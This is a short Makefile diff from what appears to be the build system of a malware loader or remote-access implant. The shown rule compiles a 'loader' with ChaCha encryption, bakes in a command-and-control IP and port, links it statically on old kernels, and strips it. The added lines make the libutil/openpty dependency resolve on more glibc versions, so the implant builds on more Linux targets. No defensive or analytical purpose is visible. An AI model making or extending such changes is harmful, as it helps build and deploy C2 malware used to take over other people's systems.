@@ -223,7 +223,12 @@ _LOADER_STATIC := $(shell [ "$(_KVER_MAJ)" -lt 4 ] 2>/dev/null && echo "-static"
 # -lutil: required for openpty() on glibc < 2.33 and static builds; glibc
 # >= 2.33 (Debian 12+, Ubuntu 24.04+) absorbed openpty into libc and removed
 # libutil.so. Auto-detect at build time so the same Makefile works everywhere.
+# Check libutil: needed for openpty on glibc < 2.33 (Debian 11 glibc 2.31 has it)
 _LUTIL := $(shell $(CC) -lutil -shared -o /dev/null -x c /dev/null 2>/dev/null && echo "-lutil" || echo "")
+# Fallback: if probe fails but openpty is in libutil, use it anyway on <2.33
+ifeq ($(_LUTIL),)
+_LUTIL := $(shell echo "void openpty(){}"|$(CC) -shared -o /dev/null -x c - -lutil 2>/dev/null && echo "-lutil" || echo "")
+endif
 $(RELEASE_DIR)/loader: $(LOADER_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
 	gcc -std=c99 -Os $(_LOADER_STATIC) -DC2_IP='"$(C2_IP)"' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) $(_LUTIL)
 	strip $@
